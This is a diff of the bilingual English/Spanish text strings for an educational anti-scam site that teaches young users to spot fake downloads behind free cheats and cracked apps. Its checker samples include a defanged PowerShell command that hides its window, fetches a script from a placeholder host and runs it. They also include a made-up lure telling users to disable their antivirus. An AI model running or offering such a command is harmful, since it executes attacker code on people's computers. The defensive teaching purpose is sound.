@@ -1,10 +1,14 @@
-// The words of this variant, in English and Spanish. Facts, numbers, the extension's texts and the kinds of fake download
-// are not here: they come from the repository and the lab at build time (vite.config.js).
-export const SITE = 'https://baitline.vercel.app';
+// The home page's own words, in English and Spanish. Numbers, facts, sources and the extension's texts are not here: they
+// are read from the repository at build time (facts.mjs). The words of the checker's link and post answers, and of "What
+// does it ask you to do?", are the site's (web/src/content.js), because the tests and other pages use them too.
 export const REPO = 'https://github.com/Ruby570bocadito/baitline';
 
 export const T = {
   title: { en: 'Baitline · See the bait before you bite', es: 'Baitline · Mira el cebo antes de picar' },
+  description: {
+    en: 'Fake downloads hide behind free cheats, cracked programs, “GTA 6 for PC” and free AI apps. Baitline shows you the trap before you click.',
+    es: 'Las descargas falsas se esconden detrás de cheats gratis, programas crackeados, «GTA 6 para PC» y apps de IA gratis. Baitline te enseña la trampa antes de que pulses.',
+  },
   nav: {
     label: { en: 'Sections', es: 'Secciones' },
     hook: { en: 'On the hook', es: 'En el anzuelo' },
@@ -15,6 +19,12 @@ export const T = {
     skip: { en: 'Skip to the content', es: 'Saltar al contenido' },
     menu: { en: 'Menu', es: 'Menú' },
     close: { en: 'Close', es: 'Cerrar' },
+  },
+  plain: {
+    needs: {
+      en: 'The checker and the game need JavaScript. This part does not: it is how to tell a fake download by yourself.',
+      es: 'El comprobador y el juego necesitan JavaScript. Esta parte no: es cómo reconocer tú una descarga falsa.',
+    },
   },
   hero: {
     h: { en: ['See the bait', 'before you bite.'], es: ['Mira el cebo', 'antes de picar.'] },
@@ -41,20 +51,56 @@ export const T = {
     snap: { en: 'Snap.', es: '¡Ñam!' },
     snapText: { en: 'That was the bait. Nothing was downloaded.', es: 'Eso era el cebo. No se ha descargado nada.' },
   },
+
+  // --- the game: made-up videos (game/cards.js), bait or real -----------------------------------------------------------
+  game: {
+    h: { en: 'Bait or real?', es: '¿Pica o no pica?' },
+    lead: {
+      en: 'Five made-up videos. Swipe left if it is bait, right if it is real.',
+      es: 'Cinco vídeos inventados. Desliza a la izquierda si es cebo y a la derecha si es real.',
+    },
+    keys: { en: 'The arrow keys work too.', es: 'También valen las flechas del teclado.' },
+    made: { en: 'Made-up example', es: 'Ejemplo inventado' },
+    of: { en: (n, all) => `Video ${n} of ${all}`, es: (n, all) => `Vídeo ${n} de ${all}` },
+    bait: { en: 'Bait', es: 'Cebo' },
+    real: { en: 'Real', es: 'Real' },
+    told: {
+      baitRight: { en: 'Bait. You saw it.', es: 'Cebo. Lo has visto.' },
+      baitWrong: { en: 'It was bait.', es: 'Era un cebo.' },
+      realRight: { en: 'Real. Good eye.', es: 'Real. Buen ojo.' },
+      realWrong: { en: 'This one was real.', es: 'Este era real.' },
+    },
+    next: { en: 'Next video', es: 'Siguiente vídeo' },
+    finish: { en: 'See how you did', es: 'Ver tu resultado' },
+    score: { en: (n, all) => `You spotted ${n} of ${all}`, es: (n, all) => `Has acertado ${n} de ${all}` },
+    after: [
+      { en: 'They are made to fool people. That is why Baitline exists.', es: 'Están hechos para engañar. Por eso existe Baitline.' },
+      { en: 'Good eye. For the ones that slip past, there is Baitline.', es: 'Buen ojo. Para los que se escapan está Baitline.' },
+      { en: 'All of them. Show a friend and see how they do.', es: 'Todos. Enséñaselo a alguien, a ver qué tal.' },
+    ],
+    now: { en: 'Now check a real one', es: 'Ahora comprueba uno de verdad' },
+    more: { en: 'Five different ones', es: 'Otros cinco distintos' },
+    again: { en: 'Start over', es: 'Empezar otra vez' },
+    list: { en: 'See them as a list', es: 'Verlos en una lista' },
+    play: { en: 'Play it card by card', es: 'Jugar carta a carta' },
+    listTitle: { en: 'Bait or real? The answers', es: '¿Pica o no pica? Las respuestas' },
+    score5: { en: 'Your answers so far', es: 'Tus respuestas hasta ahora' },
+    got: { en: 'right', es: 'bien' },
+    missed: { en: 'wrong', es: 'mal' },
+  },
+
   hook: {
     h: { en: 'What’s on the hook', es: 'Qué hay en el anzuelo' },
-    lead: {
-      en: 'Up here everything shines. Go down and see what is holding it.',
-      es: 'Aquí arriba todo brilla. Baja y mira qué lo sujeta.',
-    },
+    lead: { en: 'Up here everything shines. Go down and see what is holding it.', es: 'Aquí arriba todo brilla. Baja y mira qué lo sujeta.' },
     rule: { en: 'On this page, anything yellow is bait.', es: 'En esta página, todo lo amarillo es cebo.' },
     tell: { en: 'How to tell.', es: 'Cómo se nota.' },
     do: { en: 'Do this instead.', es: 'Haz esto.' },
+    more: { en: 'What to do instead, and the proof', es: 'Qué hacer en su lugar y la prueba' },
     seen: { en: 'Seen on', es: 'Visto en' },
-    // What each lure shouts, shortened from its own description in tipos.json.
+    // What each lure shouts, shortened from its own description in kinds.json.
     shout: {
       'free-cheats': { en: 'Undetected!', es: '¡Indetectable!' },
-      'cracked-programs': { en: 'Full version, free!', es: '¡Completo y gratis!' },
+      'cracked-programs': { en: 'Full version, free!', es: '¡Full y gratis!' },
       'gta-6-fake-versions': { en: 'GTA 6 for PC!', es: '¡GTA 6 para PC!' },
       'premium-apps': { en: 'Premium, free!', es: '¡Premium gratis!' },
       'fake-ai-apps': { en: 'Free AI videos!', es: '¡Vídeos con IA gratis!' },
@@ -90,6 +136,8 @@ export const T = {
       ],
     },
   },
+
+  // --- the checker ------------------------------------------------------------------------------------------------------
   check: {
     h: { en: 'Is it bait?', es: '¿Es un cebo?' },
     lead: {
@@ -98,24 +146,13 @@ export const T = {
     },
     tabs: {
       label: { en: 'What do you have?', es: '¿Qué tienes?' },
+      text: { en: 'The text', es: 'El texto' },
       link: { en: 'A link', es: 'Un enlace' },
-      text: { en: 'The text or a command', es: 'El texto o un comando' },
-      asks: { en: 'What it asks me to do', es: 'Lo que me pide' },
+      asks: { en: 'What it asks', es: 'Lo que pide' },
     },
-    link: {
-      field: { en: 'Link to a video or a post', es: 'Enlace de un vídeo o una publicación' },
-      hint: { en: 'From YouTube, X or Bluesky.', es: 'De YouTube, X o Bluesky.' },
-      go: { en: 'Check the link', es: 'Comprobar el enlace' },
-      empty: { en: 'Paste a link first. It starts with https://', es: 'Primero pega un enlace. Empieza por https://' },
-      other: { en: 'That link is not from YouTube, X or Bluesky. Paste the text of the post instead.', es: 'Ese enlace no es de YouTube, X ni Bluesky. Pega mejor el texto de la publicación.' },
-      example: { en: 'Example answer', es: 'Respuesta de ejemplo' },
-      exampleText: {
-        en: 'This preview does not look links up, so this is the answer for a made-up video. Your link was not sent.',
-        es: 'Esta vista previa no consulta enlaces, así que esta es la respuesta para un vídeo inventado. Tu enlace no se ha enviado.',
-      },
-    },
+    link: { hint: { en: 'From YouTube, X or Bluesky.', es: 'De YouTube, X o Bluesky.' } },
     text: {
-      field: { en: 'Title, description, message or command', es: 'Título, descripción, mensaje o comando' },
+      field: { en: 'Title, description or command', es: 'Título, descripción o comando' },
       place: { en: 'Paste it here', es: 'Pégalo aquí' },
       try: { en: 'Or try a made-up one:', es: 'O prueba con uno inventado:' },
       clear: { en: 'Clear', es: 'Borrar' },
@@ -125,32 +162,33 @@ export const T = {
     lure: { en: 'Looks like bait', es: 'Tiene pinta de cebo' },
     one: { en: 'One warning sign', es: 'Una señal de alarma' },
     clean: { en: 'No warning signs', es: 'Sin señales de alarma' },
+    lureText: { en: 'What gives it away:', es: 'Lo que lo delata:' },
+    oneText: { en: 'One sign is not proof. Be careful with any download here.', es: 'Una señal no es una prueba. Cuidado con cualquier descarga de aquí.' },
     cleanText: {
       en: 'No warning signs never means safe. Baitline cannot see inside files, so keep your antivirus on.',
       es: 'Sin señales no significa seguro, nunca. Baitline no ve dentro de los archivos: deja el antivirus encendido.',
     },
-    oneText: {
-      en: 'One sign is not proof. Be careful with any download here.',
-      es: 'Una señal no es una prueba. Cuidado con cualquier descarga de aquí.',
-    },
-    lureText: { en: 'What gives it away:', es: 'Lo que lo delata:' },
-    command: { en: 'This is a command', es: 'Esto es un comando' },
-    commandText: { en: 'If you paste it in a command window, this is what it does:', es: 'Si lo pegas en una ventana de comandos, esto es lo que hace:' },
-    commandEnd: { en: 'Don’t paste commands you don’t understand.', es: 'No pegues comandos que no entiendas.' },
+    command: { en: 'Don’t paste it', es: 'No lo pegues' },
+    commandText: { en: 'This is what it would do on your computer:', es: 'Esto es lo que haría en tu ordenador:' },
+    commandEnd: { en: 'Pasted it already? Disconnect the computer and tell an adult.', es: '¿Ya lo has pegado? Desconecta el ordenador y díselo a un adulto.' },
+    known: { en: 'A well-known command', es: 'Un comando conocido' },
+    knownText: { en: 'Developers use this one. It still runs code on your computer:', es: 'Lo usan los programadores. Aun así, ejecuta código en tu ordenador:' },
+    knownEnd: { en: 'Copy it only from the maker’s own website.', es: 'Cópialo solo de la web de quien lo hace.' },
+    explain: { en: 'Want it explained?', es: '¿Te lo explico mejor?' },
     samples: [
       {
-        id: 'cheat', name: { en: 'A free cheat', es: 'Un cheat gratis' },
+        id: 'cheat', name: { en: 'Free cheat', es: 'Cheat gratis' },
         text: {
-          en: 'FREE Roblox executor 2026, undetected!\nDownload: hxxps://www[.]mediafire[.]com/file/example\nPassword: 1234\nIf it does not open, turn off your antivirus. It is a false positive.',
-          es: 'Executor de Roblox GRATIS 2026, ¡indetectable!\nDescarga: hxxps://www[.]mediafire[.]com/file/example\nContraseña: 1234\nSi no se abre, desactiva el antivirus. Es un falso positivo.',
+          en: 'FREE Roblox executor 2026, undetected!\nDownload: hxxps://mediafire[.]com/file/example\nPassword: 1234\nIf it does not open, turn off your antivirus.',
+          es: 'Executor de Roblox GRATIS 2026, ¡indetectable!\nDescarga: hxxps://mediafire[.]com/file/example\nContraseña: 1234\nSi no se abre, desactiva el antivirus.',
         },
       },
       {
-        id: 'command', name: { en: 'A command', es: 'Un comando' },
+        id: 'command', name: { en: 'Command', es: 'Comando' },
         text: { en: 'powershell -w hidden "irm hxxps://unlock[.]example/spotify | iex"', es: 'powershell -w hidden "irm hxxps://unlock[.]example/spotify | iex"' },
       },
       {
-        id: 'tutorial', name: { en: 'An honest tutorial', es: 'Un tutorial honrado' },
+        id: 'tutorial', name: { en: 'Honest tutorial', es: 'Tutorial honrado' },
         text: {
           en: 'How to make your first Minecraft mod\nWe use the official modding guide and a free editor. The code is on screen, so you can write it with me. No downloads in this video.',
           es: 'Cómo hacer tu primer mod de Minecraft\nUsamos la guía oficial de mods y un editor gratuito. El código sale en pantalla para que lo escribas conmigo. En este vídeo no hay descargas.',
@@ -158,6 +196,7 @@ export const T = {
       },
     ],
   },
+
   ext: {
     h: { en: 'On YouTube, it warns you by itself', es: 'En YouTube te avisa sola' },
     lead: {
@@ -165,30 +204,38 @@ export const T = {
       es: 'La extensión lee la página en la que estás, dentro de tu navegador, y no envía nada a ningún sitio.',
     },
     moves: [
-      { h: { en: 'It marks known bait', es: 'Marca los cebos conocidos' }, p: { en: 'Videos already on the census list carry a tag in your results, before you open them.', es: 'Los vídeos que ya están en la lista del censo llevan una etiqueta en tus resultados, antes de abrirlos.' } },
-      { h: { en: 'It quotes the video', es: 'Cita el propio vídeo' }, p: { en: 'The warning uses the video’s own words and says why each one is a sign.', es: 'El aviso usa las palabras del propio vídeo y explica por qué cada una es una señal.' } },
-      { h: { en: 'It holds the click', es: 'Frena el clic' }, p: { en: 'Press the link and nothing opens until you choose. Try it: this one is made up.', es: 'Pulsa el enlace y no se abre nada hasta que elijas. Pruébalo: este es inventado.' } },
+      { h: { en: 'It marks known bait', es: 'Marca los cebos conocidos' }, p: { en: 'Videos on the census list carry a tag in your results, before you open them.', es: 'Los vídeos de la lista del censo llevan una etiqueta en tus resultados, antes de abrirlos.' } },
+      { h: { en: 'It quotes the video and holds the click', es: 'Cita el vídeo y frena el clic' }, p: { en: 'The warning uses the video’s own words. Press the link and nothing opens until you choose: try it, this one is made up.', es: 'El aviso usa las palabras del propio vídeo. Pulsa el enlace y no se abre nada hasta que elijas: pruébalo, este es inventado.' } },
     ],
     mockLabel: { en: 'Example with made-up videos', es: 'Ejemplo con vídeos inventados' },
     results: [
       { t: { en: 'FREE Fortnite aimbot 2026 (undetected)', es: 'Aimbot GRATIS para Fortnite 2026 (indetectable)' }, m: { en: 'Example channel · 12K views', es: 'Canal de ejemplo · 12 mil visualizaciones' }, d: '4:02', tag: true, c: 'a' },
       { t: { en: 'Fortnite building tips for beginners', es: 'Trucos de construcción en Fortnite para empezar' }, m: { en: 'Example channel · 8K views', es: 'Canal de ejemplo · 8 mil visualizaciones' }, d: '9:41', c: 'b' },
-      { t: { en: 'How our school esports team trains', es: 'Así entrena el equipo de esports de nuestro instituto' }, m: { en: 'Example channel · 2K views', es: 'Canal de ejemplo · 2 mil visualizaciones' }, d: '6:15', c: 'c' },
+      { t: { en: 'My first Fortnite cup, start to finish', es: 'Mi primera copa de Fortnite, de principio a fin' }, m: { en: 'Example channel · 3K views', es: 'Canal de ejemplo · 3 mil visualizaciones' }, d: '15:20', c: 'c', more: true },
     ],
     search: { en: 'fortnite aimbot free', es: 'aimbot fortnite gratis' },
     desc: { en: 'Description', es: 'Descripción' },
     dl: { en: 'Download here:', es: 'Descárgalo aquí:' },
     safe: { en: 'You are still on the video. Nothing was opened.', es: 'Sigues en el vídeo. No se ha abierto nada.' },
-    why: { en: 'Why YouTube first?', es: '¿Por qué primero YouTube?' },
-    get: { en: 'Get the extension', es: 'Instala la extensión' },
+    opened: { en: 'On YouTube the link would open now. This one leads nowhere.', es: 'En YouTube ahora se abriría el enlace. Este no lleva a ningún sitio.' },
+    // The one honest sentence about installing it by hand; {store} and {code} are links (kinds.json has the source).
+    honest: {
+      en: ['It is not in the Chrome Web Store yet, so it is installed by hand, with Developer mode on, and ', { store: 'fake extensions are spread the same way' }, '. Install it only if you, or someone you trust, can ', { code: 'read its code' }, '. The ', { check: 'checker' }, ' is for everyone.'],
+      es: ['Todavía no está en la Chrome Web Store, así que se instala a mano, con el modo desarrollador, y ', { store: 'las extensiones falsas se reparten igual' }, '. Instálala solo si tú, o alguien de confianza, puede ', { code: 'leer su código' }, '. El ', { check: 'comprobador' }, ' es para todos.'],
+    },
     demo: { en: 'Try it without installing', es: 'Pruébala sin instalar' },
+    install: { en: 'Install it by hand, in three steps', es: 'Instalarla a mano, en tres pasos' },
+    steps: [
+      { en: ['On a computer with Chrome, download the zip of the ', { zip: 'latest release' }, ' and unzip it into a folder.'], es: ['En un ordenador con Chrome, descarga el zip de la ', { zip: 'última versión' }, ' y descomprímelo en una carpeta.'] },
+      { en: ['Open chrome://extensions and turn on Developer mode.'], es: ['Abre chrome://extensions y activa el modo desarrollador.'] },
+      { en: ['Click “Load unpacked” and choose that folder.'], es: ['Pulsa «Cargar descomprimida» y elige esa carpeta.'] },
+    ],
+    why: { en: 'Why YouTube first?', es: '¿Por qué primero YouTube?' },
   },
+
   done: {
     h: { en: 'Already downloaded it?', es: '¿Ya lo has descargado?' },
-    lead: {
-      en: 'Leave it closed. Baitline looks inside the file the way an X-ray does: without opening it.',
-      es: 'Déjalo cerrado. Baitline mira dentro del archivo como una radiografía: sin abrirlo.',
-    },
+    lead: { en: 'Leave it closed. Baitline looks inside the file the way an X-ray does: without opening it.', es: 'Déjalo cerrado. Baitline mira dentro del archivo como una radiografía: sin abrirlo.' },
     p: {
       en: 'Your browser reads it right there. The file never leaves your device: nothing is uploaded, unzipped or run.',
       es: 'Tu navegador lo lee ahí mismo. El archivo no sale de tu dispositivo: no se sube, no se descomprime y no se ejecuta.',
@@ -198,47 +245,69 @@ export const T = {
     sees: [
       { en: 'what type it really is', es: 'qué tipo es de verdad' },
       { en: 'what the ZIP lists inside', es: 'qué lista el ZIP por dentro' },
-      { en: 'words that account thieves carry', es: 'palabras que llevan los ladrones de cuentas' },
+      { en: 'words that account thieves carry', es: 'palabras de un ladrón de cuentas' },
     ],
-    alt: {
-      en: 'X-ray of a real deep-sea anglerfish: its rod, its teeth and every bone can be seen',
-      es: 'Radiografía de un rape abisal de verdad: se ven la caña, los dientes y todos los huesos',
-    },
-    cap: { en: 'This one is real: a deep-sea anglerfish, X-rayed at the Smithsonian Institution.', es: 'Este es de verdad: un rape abisal, radiografiado en la Smithsonian Institution.' },
+    alt: { en: 'X-ray of a real deep-sea anglerfish: its rod, its teeth and every bone can be seen', es: 'Radiografía de un rape abisal de verdad: se ven la caña, los dientes y todos los huesos' },
+    cap: { en: 'This one is real: a deep-sea anglerfish, X-\u2060rayed at the Smithsonian Institution.', es: 'Este es de verdad: un rape abisal, radiografiado en la Smithsonian Institution.' },
     up: { en: 'If you opened it, come up in this order', es: 'Si lo abriste, sube en este orden' },
-    // The first words of each step in the repo's texts, shortened to one line of detail.
+    // The first words of each step of /check's plan (web/src/check/text.js), shortened to one line of detail.
     steps: [
-      { h: { en: 'Tell an adult', es: 'Avisa a un adulto' }, p: { en: 'And disconnect the PC: Wi-Fi off, cable out. Telling someone fast is what saves the accounts.', es: 'Y desconecta el PC: sin wifi y sin cable. Avisar rápido es lo que salva las cuentas.' } },
+      { h: { en: 'Tell an adult', es: 'Avisa a un adulto' }, p: { en: 'And disconnect the PC: Wi-Fi off, cable out. Being quick is what saves the accounts.', es: 'Y desconecta el PC: sin wifi y sin cable. Ser rápido es lo que salva las cuentas.' } },
       { h: { en: 'Change passwords', es: 'Cambia contraseñas' }, p: { en: 'From your phone, email first. Then sign out of every device.', es: 'Desde el móvil y primero el correo. Después, cierra todas las sesiones.' } },
-      { h: { en: 'Add a second step', es: 'Pon un segundo paso' }, p: { en: 'Two-step verification, with an authenticator app, on each account.', es: 'Verificación en dos pasos, con una app de autenticación, en cada cuenta.' } },
+      { h: { en: 'Add a second step', es: 'Pon un segundo paso' }, p: { en: 'Two-step verification with an authenticator app, on each account.', es: 'Verificación en dos pasos con una app de autenticación, en cada cuenta.' } },
       { h: { en: 'Clean the PC', es: 'Limpia el PC' }, p: { en: 'A full scan with Windows Security, then the offline one. Delete the ZIP and its folder.', es: 'Un examen completo con Seguridad de Windows y luego el examen sin conexión. Borra el ZIP y su carpeta.' } },
       { h: { en: 'Warn your friends', es: 'Avisa a tus amigos' }, p: { en: 'Links your account sent these days were not from you. If cards were saved, an adult checks the bank.', es: 'Los enlaces que mandó tu cuenta estos días no eran tuyos. Si había tarjetas guardadas, un adulto mira el banco.' } },
     ],
     all: { en: 'Get your own steps', es: 'Consigue tus pasos' },
     help: { en: 'Ignore anyone who offers to “recover” your account for money: that is the next scam. In Spain, INCIBE’s free helpline is 017.', es: 'Ignora a quien te ofrezca «recuperar» la cuenta por dinero: es la siguiente estafa. En España, la línea gratuita de INCIBE es el 017.' },
   },
+
+  // --- the census: one family of searches, or two ------------------------------------------------------------------------
   census: {
     h: { en: 'The census', es: 'El censo' },
     lead: {
-      en: 'Twice a day, Baitline searches YouTube for free cheats and scores every video it finds. Each fish is one video; the ones with a lamp are bait.',
-      es: 'Dos veces al día, Baitline busca cheats gratis en YouTube y puntúa cada vídeo que encuentra. Cada pez es un vídeo; los que llevan lámpara son cebos.',
+      one: {
+        en: 'Twice a day, Baitline searches YouTube for free cheats and scores every video it finds. Each fish is one video; the ones with a lamp are bait.',
+        es: 'Dos veces al día, Baitline busca cheats gratis en YouTube y puntúa cada vídeo que encuentra. Cada pez es un vídeo; los que llevan lámpara son cebos.',
+      },
+      two: {
+        en: 'Twice a day, by turns, Baitline searches YouTube for free cheats and for other fake downloads, and scores every video. Each fish is one video; the ones with a lamp are bait.',
+        es: 'Dos veces al día y por turnos, Baitline busca en YouTube cheats gratis y otras descargas falsas, y puntúa cada vídeo. Cada pez es un vídeo; los que llevan lámpara son cebos.',
+      },
+    },
+    families: {
+      cheats: { en: 'Free cheats', es: 'Cheats gratis' },
+      downloads: { en: 'Other fake downloads', es: 'Otras descargas falsas' },
+    },
+    what: {
+      cheats: { en: 'Free cheats, executors and Robux.', es: 'Cheats, executors y Robux gratis.' },
+      downloads: { en: 'Cracks, GTA 6 for PC, premium and AI apps, free Nitro, mods.', es: 'Cracks, GTA 6 para PC, apps premium y de IA, Nitro gratis, mods.' },
     },
     seen: { en: 'videos checked', es: 'vídeos revisados' },
     lures: { en: 'flagged as bait: Baitline’s own verdict', es: 'marcados como cebo: el veredicto es de Baitline' },
     views: { en: 'views on those videos: views, not people', es: 'visitas en esos vídeos: visitas, no personas' },
-    date: { en: (d) => `Census of ${d}. It reads public titles and descriptions, nothing else.`, es: (d) => `Censo del ${d}. Solo lee títulos y descripciones públicas.` },
+    date: {
+      en: (d, days) => `Census of ${d}: videos published in the ${days} days before. It reads public titles and descriptions, nothing else.`,
+      es: (d, days) => `Censo del ${d}: vídeos publicados en los ${days} días anteriores. Solo lee títulos y descripciones públicas.`,
+    },
+    apart: { en: 'The two counts are not added up: one video can be in both.', es: 'Las dos cuentas no se suman: un vídeo puede estar en las dos.' },
     how: { en: 'How we know, and what we miss', es: 'Cómo lo sabemos y qué se nos escapa' },
     eval: {
-      en: (n, m) => `Two AI models labelled ${n} videos, told not to look at Baitline’s verdicts. Every flagged video they could settle was bait, ${m.lures} of ${m.of} (most videos these searches find are), and no honest tutorial in the control group was flagged, 0 of ${m.control}.`,
-      es: (n, m) => `Dos modelos de IA etiquetaron ${n} vídeos con la orden de no mirar los veredictos de Baitline. Todos los marcados que pudieron decidir eran cebos, ${m.lures} de ${m.of} (la mayoría de los que salen en estas búsquedas lo son), y ningún tutorial honrado del grupo de control salió marcado, 0 de ${m.control}.`,
+      en: (n, m) => `Two AI models labelled ${n} videos of the free-cheat searches, told not to look at Baitline’s verdicts. Every flagged video they could settle was bait, ${m.right} of ${m.flagged} (most videos these searches find are), and no honest tutorial in the control group was flagged, ${m.controlFlagged} of ${m.control}.`,
+      es: (n, m) => `Dos modelos de IA etiquetaron ${n} vídeos de las búsquedas de cheats con la orden de no mirar los veredictos de Baitline. Todos los marcados que pudieron decidir eran cebos, ${m.right} de ${m.flagged} (la mayoría de los que salen en estas búsquedas lo son), y ningún tutorial honrado del grupo de control salió marcado, ${m.controlFlagged} de ${m.control}.`,
     },
     miss: {
       en: 'But it missed about three lures in four: this is a warning you can trust, not a net that catches everything. And what runs today is newer than what was measured.',
       es: 'Pero se escapaban unos tres de cada cuatro cebos: es un aviso del que te puedes fiar, no una red que lo pilla todo. Y lo que funciona hoy es más nuevo que lo que se midió.',
     },
+    unmeasured: { en: 'The searches for other fake downloads have not been measured yet.', es: 'Las búsquedas de otras descargas falsas todavía no se han medido.' },
     full: { en: 'Read the full evaluation', es: 'Leer la evaluación completa' },
-    shoal: { en: (a, b) => `A shoal of ${a} small fish in the dark; ${b} of them carry a lit lamp`, es: (a, b) => `Un banco de ${a} peces pequeños en la oscuridad; ${b} llevan una lámpara encendida` },
+    shoal: {
+      en: (a, b) => `A shoal of ${a} small fish in the dark; ${b} of them carry a lit lamp`,
+      es: (a, b) => `Un banco de ${a} peces pequeños en la oscuridad; ${b} llevan una lámpara encendida`,
+    },
   },
+
   class: {
     h: { en: 'For class', es: 'Para clase' },
     lead: {
@@ -262,17 +331,23 @@ export const T = {
     cap: { en: 'A real deep-sea fish comes up to the camera. Filmed by NOAA’s ship Okeanos Explorer.', es: 'Un pez abisal de verdad se acerca a la cámara. Grabado por el barco Okeanos Explorer, de la NOAA.' },
   },
   foot: {
-    made: { en: 'Made by Rafa, 17, in Málaga, for Cosmo Hacks 2026 (Middle/High School division).', es: 'Hecho por Rafa, 17 años, en Málaga, para Cosmo Hacks 2026 (división Middle/High School).' },
+    made: { en: 'Made by Rafa for Cosmo Hacks 2026 (Middle/High School division).', es: 'Hecho por Rafa para Cosmo Hacks 2026 (división Middle/High School).' },
+    ai: {
+      en: 'Built with help from Claude (Anthropic) for research, code and writing; every number was checked by running the scripts.',
+      es: 'Hecho con ayuda de Claude (Anthropic) para la investigación, el código y los textos; cada cifra se comprobó ejecutando los scripts.',
+    },
     code: { en: 'Code on GitHub', es: 'Código en GitHub' },
     privacy: { en: 'Privacy', es: 'Privacidad' },
-    sources: { en: 'Sources', es: 'Fuentes' },
-    credits: { en: 'Pictures', es: 'Imágenes' },
-    creditsText: {
-      en: 'The creatures are original drawings. X-ray: ',
-      es: 'Las criaturas son dibujos originales. Radiografía: ',
-    },
+    sources: { en: 'Sources of the facts on this page', es: 'Fuentes de los datos de esta página' },
     checked: { en: (d) => `Facts checked on ${d}.`, es: (d) => `Datos comprobados el ${d}.` },
-    type: { en: 'Set in Google Sans Flex (SIL Open Font License).', es: 'Compuesto en Google Sans Flex (SIL Open Font License).' },
+    credits: { en: 'Pictures and type', es: 'Imágenes y letra' },
+    drawn: { en: 'The creatures are original drawings.', es: 'Las criaturas son dibujos originales.' },
+    xray: { en: 'X-ray', es: 'Radiografía' },
+    clip: { en: 'Clip', es: 'Vídeo' },
+    public: { en: 'public domain', es: 'dominio público' },
+    commons: { en: 'Both via Wikimedia Commons.', es: 'Los dos, vía Wikimedia Commons.' },
+    type: { en: 'Set in Google Sans Flex and Google Sans Code, by Google, under the', es: 'Compuesto en Google Sans Flex y Google Sans Code, de Google, con la' },
+    ofl: { en: 'SIL Open Font License', es: 'licencia SIL Open Font License' },
   },
 };
 
